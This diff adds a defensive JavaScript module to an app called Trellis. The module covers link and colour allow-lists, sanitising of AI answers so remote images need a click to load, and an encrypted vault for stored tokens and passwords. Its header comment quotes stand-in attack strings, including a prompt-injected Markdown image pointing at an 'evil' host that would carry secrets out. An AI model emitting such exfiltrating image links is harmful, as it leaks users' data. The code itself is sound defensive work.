@@ -1,0 +1,309 @@
+/* Trellis red-team client fixes, part 1 (prefix rtc). Loaded right after js/storage.js, before js/core.js, so the secret
+ * store is in place before anything reads a credential. Part 2 (UI, notices, AI rendering hooks): js/redteam-client.js.
+ * Tests: test/redteam-client.smoke.js (RTC-xx). Findings: WEB-01..04, SUP-01..06 (docs/SECURITY-MODEL.md).
+ *
+ *  1. TrellisSafe.url(u) / safeUrl(u): the link allow-list (http, https, mailto, tel, obsidian:, trellis: and the app's own
+ *     #routes); anything else ("javascript:", "data:", "vbscript:" …) gives "". TrellisSafe.color(c, fallback) /
+ *     safeColor(c, fallback): CSS colour tokens only (#hex, rgb()/hsl() with numbers, a colour name, var(--x)), so a colour
+ *     field can't carry "red;background:url(https://evil/)". TrellisSafe.cleanData(o): the same rules applied to records that
+ *     arrive through sync, import or storage (colour fields dropped when invalid, script URLs in url/href fields removed).
+ *  2. TrellisSafe.sha256Hex(text): Web Crypto SHA-256, the identity of shared plug-in code (js/wave5-big.js).
+ *  3. TrellisSafe.aiHTML(html): AI answers (chat, AI search overview) never load a remote image by themselves: each one
+ *     becomes a "load image from <host>" button (prompt-injected ![](https://evil/?d=secret) can't exfiltrate with zero
+ *     clicks); links open with rel="noopener noreferrer" and show their domain. TrellisSafe.remoteImages(md) lists the hosts
+ *     of remote images in Markdown (the AI writer warns before the text is inserted).
+ *  4. TrellisVault: secrets the browser builds used to keep in plain localStorage (self-hosted sync token, WebDAV password,
+ *     Google refresh token and OAuth client secret, capture token, remembered sync-encryption keys, Trello / Microsoft /
+ *     Dropbox tokens, issue-source tokens) are AES-GCM encrypted with a non-extractable key kept in IndexedDB (the scheme
+ *     the AI key already uses, js/appflowy-ai.js). Values are decrypted once into memory, so existing synchronous readers
+ *     keep working through TrellisStorage.meta; meta itself (localStorage and its IndexedDB mirror), backups, exports and
+ *     sync never see them. Plain values found on first load are moved in and deleted. Without IndexedDB / Web Crypto,
+ *     new secrets stay in memory for the session only. Native apps keep using the OS keychain (js/platform.js).
+ */
+"use strict";
+(function () {
+  if (typeof window === "undefined") return;
+  const W = window;
+  const IT = (k, fb, v) => (typeof LX === "function" ? LX("rtc." + k, fb, v) : String(fb).replace(/\{(\w+)\}/g, (m, n) => (v && n in v ? v[n] : m)));
+
+  /* ======================================================================
+     1. URL AND COLOUR ALLOW-LISTS (WEB-04)
+     ====================================================================== */
+  const CTRL = /[\u0000-\u0020\u007f-\u009f\u00ad\u200b-\u200f\u2028-\u202e\u2060-\u206f\ufeff]/g;
+  const LINK_SCHEMES = /^(https?|mailto|tel|obsidian|trellis)$/i;
+  /** A link target safe to put in href, or "". opts.schemes: a RegExp of extra allowed schemes. */
+  function safeUrl(u, opts) {
+    const raw = String(u == null ? "" : u).trim();
+    if (!raw) return "";
+    if (/^#[\w\-/:.%?=&~]*$/.test(raw)) return raw; // the app's own routes (#inbox, #project-x, #task/abc)
+    const s = raw.replace(CTRL, "");
+    const m = /^([a-z][a-z0-9+.-]*):/i.exec(s);
+    if (!m) return "";
+    if (LINK_SCHEMES.test(m[1]) || (opts && opts.schemes && opts.schemes.test(m[1]))) {
+      if (/^https?$/i.test(m[1]) && !/^https?:\/\/[^\s/?#]+/i.test(s)) return "";
+      return raw;
+    }
+    return "";
+  }
+  /** Script-capable URL ("javascript:", "vbscript:", "data:text/html" …): never kept in a stored url/href field. */
+  const scriptUrl = u => { const s = String(u == null ? "" : u).replace(CTRL, "").toLowerCase(); return /^(javascript|vbscript|livescript|mocha):/.test(s) || /^data:(text\/html|application\/xhtml|text\/xml|application\/xml)/.test(s); };
+  const NAMED = /^[a-z]{3,24}$/i;
+  const NUM = "\\s*-?(?:\\d+\\.?\\d*|\\.\\d+)(?:%|deg|rad|turn)?\\s*";
+  const FN = new RegExp(`^(?:rgba?|hsla?|hwb|lab|lch|oklab|oklch)\\((?:${NUM}[,/]?){2,4}${NUM}?\\)$`, "i");
+  /** A CSS colour token, or `fallback` ("" by default). */
+  function safeColor(c, fallback) {
+    const s = String(c == null ? "" : c).trim();
+    if (!s) return fallback === undefined ? "" : fallback;
+    if (/^#(?:[0-9a-f]{3,4}|[0-9a-f]{6}|[0-9a-f]{8})$/i.test(s) || NAMED.test(s) || FN.test(s) || /^var\(--[a-z0-9-]{1,40}\)$/i.test(s)) return s;
+    return fallback === undefined ? "" : fallback;
+  }
+  const COLOR_KEY = /^(color|colour)$/i;
+  const URL_KEY = /^(url|href|link|src)$/i;
+  /** Clean records in place: drop invalid colour values and script URLs. Returns the number of values removed. */
+  function cleanData(root, depth) {
+    let n = 0; const seen = new Set();
+    const walk = (o, d) => {
+      if (!o || typeof o !== "object" || d > 12 || seen.has(o)) return; seen.add(o);
+      if (Array.isArray(o)) { for (const x of o) walk(x, d + 1); return; }
+      for (const k of Object.keys(o)) {
+        const v = o[k];
+        if (typeof v === "string") {
+          if (COLOR_KEY.test(k) && v && !safeColor(v)) { delete o[k]; n++; }
+          else if (URL_KEY.test(k) && scriptUrl(v)) { delete o[k]; n++; }
+        } else if (v && typeof v === "object") {
+          if (k === "tagColors" && !Array.isArray(v)) { for (const t of Object.keys(v)) if (typeof v[t] === "string" && v[t] && !safeColor(v[t])) { delete v[t]; n++; } }
+          walk(v, d + 1);
+        }
+      }
+    };
+    walk(root, depth || 0);
+    return n;
+  }
+
+  /* ======================================================================
+     2. SHA-256 (SUP-01 / WEB-01)
+     ====================================================================== */
+  const subtle = () => (W.crypto && W.crypto.subtle) || null;
+  /** SHA-256 of a string (UTF-8) or bytes → lowercase hex; "" when Web Crypto is missing (callers must fail closed). */
+  async function sha256Hex(data) {
+    const c = subtle(); if (!c) return "";
+    const buf = typeof data === "string" ? new TextEncoder().encode(data) : data;
+    const h = await c.digest("SHA-256", buf);
+    return [...new Uint8Array(h)].map(b => b.toString(16).padStart(2, "0")).join("");
+  }
+
+  /* ======================================================================
+     3. AI OUTPUT: NO ZERO-CLICK REMOTE LOADS (SUP-02)
+     ====================================================================== */
+  const hostOf = u => { try { const x = new URL(u, "https://invalid.invalid/"); return x.host === "invalid.invalid" ? "" : x.host; } catch (e) { return ""; } };
+  const localImg = s => /^blob:/i.test(s) || /^data:image\/(png|jpe?g|gif|webp|bmp|avif);/i.test(s);
+  /** Markdown → the hosts of remote images it would load (deduplicated). */
+  function remoteImages(md) {
+    const out = new Set(); const s = String(md || "");
+    s.replace(/!\[[^\]]*\]\(\s*<?([^)\s>]+)/g, (m, u) => { if (!localImg(u)) { const h = hostOf(u); if (h) out.add(h); } return m; });
+    s.replace(/<img\b[^>]*\bsrc\s*=\s*["']?([^"'\s>]+)/gi, (m, u) => { if (!localImg(u)) { const h = hostOf(u); if (h) out.add(h); } return m; });
+    return [...out];
+  }
+  /** Sanitised HTML of an AI answer → the same with remote images held back and links labelled. */
+  function aiHTML(html) {
+    if (typeof document === "undefined") return String(html || "").replace(/<img\b[^>]*>/gi, "");
+    const tpl = document.createElement("template"); tpl.innerHTML = String(html == null ? "" : html);
+    const root = tpl.content;
+    root.querySelectorAll("img, image, picture source, video, audio, source, track, input[type=image], iframe, object, embed, link, meta, base, style").forEach(el => {
+      const tag = el.tagName.toLowerCase();
+      const src = el.getAttribute("src") || el.getAttribute("data") || el.getAttribute("poster") || el.getAttribute("href") || "";
+      if (tag === "img" && localImg(src)) { el.removeAttribute("srcset"); el.setAttribute("referrerpolicy", "no-referrer"); return; }
+      if (tag === "img" && /^https?:/i.test(src)) {
+        const host = hostOf(src);
+        const b = document.createElement("button"); b.type = "button"; b.className = "btn sm rtc-img-ph"; b.dataset.act = "rtc-img-load"; b.dataset.src = src;
+        b.title = src.slice(0, 300); if (el.getAttribute("alt")) b.dataset.alt = el.getAttribute("alt").slice(0, 200);
+        b.textContent = IT("imgHeld", "Image from {host} (not loaded). Load it", { host: host || "?" });
+        el.replaceWith(b); return;
+      }
+      el.remove();
+    });
+    root.querySelectorAll("[style]").forEach(el => { if (/url\s*\(|image-set|@import|expression/i.test(el.getAttribute("style"))) el.removeAttribute("style"); });
+    root.querySelectorAll("[srcset], [background], [ping]").forEach(el => { el.removeAttribute("srcset"); el.removeAttribute("background"); el.removeAttribute("ping"); });
+    root.querySelectorAll("a[href]").forEach(a => {
+      if (a.dataset.act) return; // the app's own in-page links (citations, [[task:…]])
+      const href = safeUrl(a.getAttribute("href"));
+      if (!href) { a.removeAttribute("href"); return; }
+      a.setAttribute("href", href); a.target = "_blank"; a.rel = "noopener noreferrer"; a.setAttribute("referrerpolicy", "no-referrer");
+      const host = /^https?:/i.test(href) ? hostOf(href) : "";
+      if (host && !a.textContent.toLowerCase().includes(host.toLowerCase().replace(/^www\./, ""))) {
+        const d = document.createElement("span"); d.className = "rtc-dom muted"; d.textContent = " (" + host + ")"; a.appendChild(d);
+      }
+      a.title = href.slice(0, 300);
+    });
+    return tpl.innerHTML;
+  }
+
+  W.TrellisSafe = { url: safeUrl, color: safeColor, scriptUrl, cleanData, sha256Hex, aiHTML, remoteImages, hostOf, t: IT };
+  if (typeof W.safeUrl !== "function") W.safeUrl = safeUrl;
+  if (typeof W.safeColor !== "function") W.safeColor = safeColor;
+
+  /* ======================================================================
+     4. TRELLIS VAULT (WEB-03 / SUP-05)
+     ====================================================================== */
+  const VKEY = "trellis-vault-v1"; // localStorage {v: 1, items: {name: {iv, data}}} (ciphertext only)
+  const lsGet = k => { try { return W.localStorage.getItem(k); } catch (e) { return null; } };
+  const lsSet = (k, v) => { try { if (v == null) W.localStorage.removeItem(k); else W.localStorage.setItem(k, v); return true; } catch (e) { return false; } };
+  const b64 = buf => { let s = ""; const u = new Uint8Array(buf); for (let i = 0; i < u.length; i += 0x8000) s += String.fromCharCode.apply(null, u.subarray(i, i + 0x8000)); return btoa(s); };
+  const unb64 = s => Uint8Array.from(atob(s), c => c.charCodeAt(0));
+  const V = { mode: "pending", cache: new Map(), pending: new Map(), stats: { migrated: 0, decrypted: 0, failed: 0 } };
+  const readStore = () => { try { const o = JSON.parse(lsGet(VKEY) || "null"); return o && o.items && typeof o.items === "object" ? o.items : {}; } catch (e) { return {}; } };
+  const writeStore = items => lsSet(VKEY, Object.keys(items).length ? JSON.stringify({ v: 1, items }) : null);
+  let keyP = null;
+  function deviceKey() {
+    if (keyP) return keyP;
+    keyP = new Promise((res, rej) => {
+      if (!subtle() || !W.indexedDB) return rej(new Error("no crypto"));
+      let r; try { r = W.indexedDB.open("trellis-vault", 1); } catch (e) { return rej(e); }
+      r.onupgradeneeded = () => r.result.createObjectStore("keys");
+      r.onerror = () => rej(r.error || new Error("idb"));
+      r.onsuccess = () => {
+        const db = r.result;
+        try {
+          const q = db.transaction("keys").objectStore("keys").get("device");
+          q.onerror = () => rej(q.error);
+          q.onsuccess = async () => {
+            if (q.result) return res(q.result);
+            try {
+              const k = await subtle().generateKey({ name: "AES-GCM", length: 256 }, false, ["encrypt", "decrypt"]);
+              const tx = db.transaction("keys", "readwrite"); tx.objectStore("keys").put(k, "device");
+              tx.oncomplete = () => res(k); tx.onerror = () => rej(tx.error);
+            } catch (e) { rej(e); }
+          };
+        } catch (e) { rej(e); }
+      };
+    });
+    keyP.catch(() => { keyP = null; });
+    return keyP;
+  }
+  async function enc(v) { const k = await deviceKey(); const iv = W.crypto.getRandomValues(new Uint8Array(12)); const ct = await subtle().encrypt({ name: "AES-GCM", iv }, k, new TextEncoder().encode(v)); return { iv: b64(iv), data: b64(ct) }; }
+  async function dec(env) { const k = await deviceKey(); const pt = await subtle().decrypt({ name: "AES-GCM", iv: unb64(env.iv) }, k, unb64(env.data)); return new TextDecoder().decode(pt); }
+  let chain = Promise.resolve();
+  /** Write (or delete) one value: memory now, encrypted storage next (serialised). */
+  function vset(name, value) {
+    name = String(name);
+    const v = value == null || value === "" ? null : String(value);
+    if (v == null) V.cache.delete(name); else V.cache.set(name, v);
+    V.pending.set(name, (V.pending.get(name) || 0) + 1);
+    const job = chain.then(async () => {
+      try {
+        if (v == null) { const it = readStore(); if (name in it) { delete it[name]; writeStore(it); } return true; }
+        if (V.mode === "memory") return false;
+        const e = await enc(v); const it = readStore(); it[name] = e; writeStore(it); return true;
+      } catch (e) { V.mode = "memory"; return false; }
+      finally { const n = (V.pending.get(name) || 1) - 1; if (n) V.pending.set(name, n); else V.pending.delete(name); }
+    });
+    chain = job.catch(() => {});
+    return job;
+  }
+  async function decryptAll(onlyMissing) {
+    const items = readStore(); const names = new Set(Object.keys(items));
+    for (const name of names) {
+      if (V.pending.has(name) || (onlyMissing && V.cache.has(name))) continue;
+      try { V.cache.set(name, await dec(items[name])); V.stats.decrypted++; } catch (e) { V.stats.failed++; }
+    }
+    if (!onlyMissing) for (const name of [...V.cache.keys()]) if (!names.has(name) && !V.pending.has(name) && V.mode !== "memory") V.cache.delete(name);
+  }
+  /* plain "trellis-secret:<name>" values (js/platform.js web fallback, before this fix) → vault "pf:<name>" */
+  async function migratePlainSecrets() {
+    if (V.mode === "memory") return 0;
+    let n = 0; const keys = [];
+    try { for (let i = 0; i < W.localStorage.length; i++) { const k = W.localStorage.key(i); if (k && k.startsWith("trellis-secret:")) keys.push(k); } } catch (e) { return 0; }
+    for (const k of keys) { const v = lsGet(k); if (v != null && v !== "") { if (await vset("pf:" + k.slice(15), v)) { lsSet(k, null); n++; } } else lsSet(k, null); }
+    V.stats.migrated += n; return n;
+  }
+  const Vault = {
+    get mode() { return V.mode; },
+    stats: V.stats,
+    /** Resolves once stored values are decrypted (or it is clear that they can't be). */
+    ready: null,
+    peek: name => (V.cache.has(String(name)) ? V.cache.get(String(name)) : null),
+    async get(name) { await Vault.ready; return Vault.peek(name); },
+    set: (name, v) => vset(name, v),
+    del: name => vset(name, null),
+    has: name => V.cache.has(String(name)),
+    names: () => [...V.cache.keys()],
+    /** Re-read storage (another tab changed it). */
+    async reload() { await Vault.ready; await chain; await decryptAll(false); try { W.dispatchEvent(new CustomEvent("trellis-vault-change")); } catch (e) {} },
+    flush: () => chain,
+  };
+  Vault.ready = (async () => {
+    try { await deviceKey(); V.mode = "encrypted"; } catch (e) { V.mode = "memory"; }
+    if (V.mode === "encrypted") { await decryptAll(true); await migratePlainSecrets(); }
+    return V.mode;
+  })();
+  W.TrellisVault = Vault;
+  W.addEventListener("storage", e => { if (e.key === VKEY) Vault.reload(); });
+
+  /* ---------- device meta: credential fields live in the vault, not in "trellis-device-v1" ---------- */
+  const TS = typeof TrellisStorage !== "undefined" ? TrellisStorage : null;
+  /** meta key → the fields that are secrets ("*" = the whole value). */
+  const SECRET_META = { w5dServer: ["token"], webdav: ["password"], w5bTrello: ["token"], gxMs: ["accessToken", "refreshToken", "token"], gxDropbox: ["accessToken", "refreshToken", "token"], syncEncKeys: "*", gxSources: "*" };
+  Vault.SECRET_META = SECRET_META;
+  if (TS && TS.meta && !TS.meta._rtc) {
+    const M = TS.meta; const g0 = M.get.bind(M), s0 = M.set.bind(M), p0 = M.patch.bind(M);
+    const full = k => ((M.WS_KEYS || []).includes(k) && typeof M.wsPrefix === "function" ? M.wsPrefix() : "") + k;
+    const vname = (k, f) => "meta:" + full(k) + (f ? "#" + f : "");
+    M.get = function (k, def) {
+      const spec = SECRET_META[k]; if (!spec) return g0(k, def);
+      if (spec === "*") { const s = Vault.peek(vname(k)); if (s == null) return g0(k, def); try { return JSON.parse(s); } catch (e) { return def; } }
+      const v = g0(k, undefined); const add = {}; let any = false;
+      for (const f of spec) { const s = Vault.peek(vname(k, f)); if (s != null) { add[f] = s; any = true; } }
+      if (!any) return v === undefined ? def : v;
+      return Object.assign({}, v && typeof v === "object" ? v : {}, add);
+    };
+    M.set = function (k, v) {
+      const spec = SECRET_META[k]; if (!spec) return s0(k, v);
+      if (spec === "*") { vset(vname(k), v == null ? null : JSON.stringify(v)); s0(k, undefined); return v; }
+      if (v == null || typeof v !== "object") { spec.forEach(f => vset(vname(k, f), null)); return s0(k, v); }
+      const copy = Object.assign({}, v);
+      spec.forEach(f => { if (f in copy) { const x = copy[f]; vset(vname(k, f), x == null || x === "" ? null : typeof x === "string" ? x : JSON.stringify(x)); delete copy[f]; } });
+      s0(k, copy); return v;
+    };
+    M.patch = function (k, obj) { if (SECRET_META[k] === "*") return M.set(k, Object.assign({}, M.get(k, {}) || {}, obj)); return p0(k, obj); };
+    M._rtc = true;
+    /* move plain credential fields of every workspace's meta into the vault (first load after the fix, and after the
+       IndexedDB mirror restored an older copy) */
+    Vault.migrateMeta = function () {
+      if (V.mode === "memory") return 0;
+      let raw = null; try { raw = JSON.parse(lsGet("trellis-device-v1") || "null"); } catch (e) { raw = null; }
+      if (!raw || typeof raw !== "object") return 0;
+      let n = 0;
+      for (const rk of Object.keys(raw)) {
+        const m = /^(ws:[^:]+:)?([\w-]+)$/.exec(rk); const spec = m && SECRET_META[m[2]]; if (!spec) continue;
+        const v = raw[rk]; if (v == null) continue;
+        if (spec === "*") { if (!V.cache.has("meta:" + rk)) vset("meta:" + rk, JSON.stringify(v)); delete raw[rk]; n++; continue; }
+        if (typeof v !== "object") continue;
+        for (const f of spec) if (v[f] != null && v[f] !== "") { if (!V.cache.has("meta:" + rk + "#" + f)) vset("meta:" + rk + "#" + f, typeof v[f] === "string" ? v[f] : JSON.stringify(v[f])); delete v[f]; n++; }
+          else if (f in v) { delete v[f]; }
+      }
+      if (n) { M._replace(raw); s0("rtcVault", 1); V.stats.migrated += n; }
+      return n;
+    };
+    Vault.ready = Vault.ready.then(mode => { try { Vault.migrateMeta(); } catch (e) { /* keep going */ } return mode; });
+  }
+
+  /* ---------- the app waits (briefly) for decrypted credentials before it starts, and cleans incoming records ---------- */
+  const bounded = (p, ms) => Promise.race([p, new Promise(r => setTimeout(r, ms))]);
+  if (TS && typeof TS.choose === "function" && !TS.choose._rtc) {
+    const c0 = TS.choose;
+    TS.choose = function () {
+      const store = c0.apply(this, arguments);
+      if (store && typeof store.init === "function") {
+        const i0 = store.init;
+        store.init = async function () {
+          const r = await i0.apply(this, arguments);
+          try { await bounded(Vault.ready, 3000); if (Vault.migrateMeta) Vault.migrateMeta(); } catch (e) { /* start anyway */ }
+          try { if (r) { cleanData(r.tasks); cleanData(r.projects); cleanData(r.pages); cleanData(r.settings); } } catch (e) { /* */ }
+          return r;
+        };
+      }
+      return store;
+    };
+    TS.choose._rtc = true;
+  }
+})();
